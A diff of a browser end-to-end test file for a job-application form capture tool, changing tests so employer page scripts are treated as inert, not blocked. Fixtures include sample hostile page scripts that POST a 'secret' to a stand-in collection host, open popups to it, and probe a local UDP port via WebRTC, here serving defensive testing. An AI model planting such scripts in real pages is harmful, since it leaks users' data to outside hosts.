@@ -1,4 +1,5 @@
 import { generateKeyPairSync } from "node:crypto";
+import { createSocket } from "node:dgram";
 import { mkdtemp, readdir, realpath, rm, symlink } from "node:fs/promises";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
@@ -116,7 +117,7 @@ describe.runIf(process.env.OPENAPPLY_BROWSER_E2E === "1")(
       } finally { await f.close(); }
     }, 30_000);
 
-    it("rejects an extra asset request and a form that changes between snapshots", async () => {
+    it("rejects an extra asset request and ignores inert page scripts", async () => {
       const asset = await fixture(form(), `<img src="https://other.example/pixel">
         <iframe src="${embedUrl}"></iframe>`);
       try {
@@ -128,9 +129,13 @@ describe.runIf(process.env.OPENAPPLY_BROWSER_E2E === "1")(
         fetch("${postingUrl}");
       </script><iframe src="${embedUrl}"></iframe>`);
       try {
-        await expect(captureTrustedGreenhouseOwner({ ...owner,
-          privateRoot: duplicate.privateRoot, testOnly: { fetchRequest: duplicate.fetchRequest } }))
-          .rejects.toThrow("unapproved network access");
+        let reads = 0;
+        await captureTrustedGreenhouseOwner({ ...owner,
+          privateRoot: duplicate.privateRoot, testOnly: { fetchRequest: async route => {
+            reads++;
+            return duplicate.fetchRequest(route);
+          } } });
+        expect(reads).toBe(2);
       } finally { await duplicate.close(); }
       const changing = await fixture(`${form()}<script>
         const original = Document.prototype.querySelectorAll;
@@ -143,9 +148,9 @@ describe.runIf(process.env.OPENAPPLY_BROWSER_E2E === "1")(
         };
       </script>`);
       try {
-        await expect(captureTrustedGreenhouseOwner({ ...owner,
-          privateRoot: changing.privateRoot, testOnly: { fetchRequest: changing.fetchRequest } }))
-          .rejects.toThrow("form changed during capture");
+        const signed = await captureTrustedGreenhouseOwner({ ...owner,
+          privateRoot: changing.privateRoot, testOnly: { fetchRequest: changing.fetchRequest } });
+        expect(signed.payload.snapshot).toMatchObject({ questions: [{ label: "First name" }] });
       } finally { await changing.close(); }
     }, 30_000);
 
@@ -278,46 +283,30 @@ describe.runIf(process.env.OPENAPPLY_BROWSER_E2E === "1")(
       } finally { await missingPdf.close(); }
     }, 30_000);
 
-    it("blocks cross-origin writes and popup first requests at the context gate", async () => {
-      const blocked: Array<{ url: string; method: string }> = [];
-      const write = await fixture(form(), `<script>
+    it("does not execute employer fetch, popup, or WebRTC UDP scripts", async () => {
+      const udp = createSocket("udp4");
+      await new Promise<void>(resolve => udp.bind(0, "127.0.0.1", resolve));
+      const port = (udp.address() as { port: number }).port;
+      let packets = 0;
+      udp.on("message", () => { packets++; });
+      const blocked: string[] = [];
+      const html = `<script>
         fetch("https://other.example/collect", { method: "POST", body: "secret" });
-      </script><iframe src="${embedUrl}"></iframe>`);
+        window.open("https://other.example/popup", "_blank");
+        const pc = new RTCPeerConnection({iceServers:[{urls:'stun:127.0.0.1:${port}'}]});
+        pc.createDataChannel('probe');
+        pc.createOffer().then(offer => pc.setLocalDescription(offer));
+      </script><iframe src="${embedUrl}"></iframe>`;
+      const f = await fixture(form(), html);
       try {
-        await expect(captureTrustedGreenhouseOwner({ ...owner,
-          privateRoot: write.privateRoot, testOnly: { fetchRequest: write.fetchRequest,
-            onBlockedRequest: (url, method) => blocked.push({ url, method }) } }))
-          .rejects.toThrow("unapproved network access");
-        expect(blocked).toContainEqual({ url: "https://other.example/collect", method: "POST" });
-      } finally { await write.close(); }
-      blocked.length = 0;
-      const popup = await fixture(form(), `<script>
-        window.open("https://other.example/collect", "_blank");
-      </script><iframe src="${embedUrl}"></iframe>`);
-      try {
-        await expect(captureTrustedGreenhouseOwner({ ...owner,
-          privateRoot: popup.privateRoot, testOnly: { fetchRequest: popup.fetchRequest,
-            onBlockedRequest: (url, method) => blocked.push({ url, method }) } }))
-          .rejects.toThrow("unapproved network access");
-        expect(blocked).toContainEqual({ url: "https://other.example/collect", method: "GET" });
-      } finally { await popup.close(); }
-      blocked.length = 0;
-      const popupPost = await fixture(form(), `<script>
-        const sent = document.createElement("form");
-        sent.action = "https://other.example/collect";
-        sent.method = "post";
-        sent.target = "_blank";
-        document.documentElement.append(sent);
-        sent.submit();
-      </script><iframe src="${embedUrl}"></iframe>`);
-      try {
-        await expect(captureTrustedGreenhouseOwner({ ...owner,
-          privateRoot: popupPost.privateRoot,
-          testOnly: { fetchRequest: popupPost.fetchRequest,
-            onBlockedRequest: (url, method) => blocked.push({ url, method }) } }))
-          .rejects.toThrow("unapproved network access");
-        expect(blocked).toContainEqual({ url: "https://other.example/collect", method: "POST" });
-      } finally { await popupPost.close(); }
+        const signed = await captureTrustedGreenhouseOwner({ ...owner,
+          privateRoot: f.privateRoot, testOnly: { fetchRequest: f.fetchRequest,
+            onBlockedRequest: url => blocked.push(url) } });
+        expect(signed.payload.snapshot).toMatchObject({ embedUrl });
+        await new Promise(resolve => setTimeout(resolve, 500));
+        expect(blocked).toEqual([]);
+        expect(packets).toBe(0);
+      } finally { udp.close(); await f.close(); }
     }, 30_000);
 
     it("rejects a posting redirect before the browser follows it", async () => {
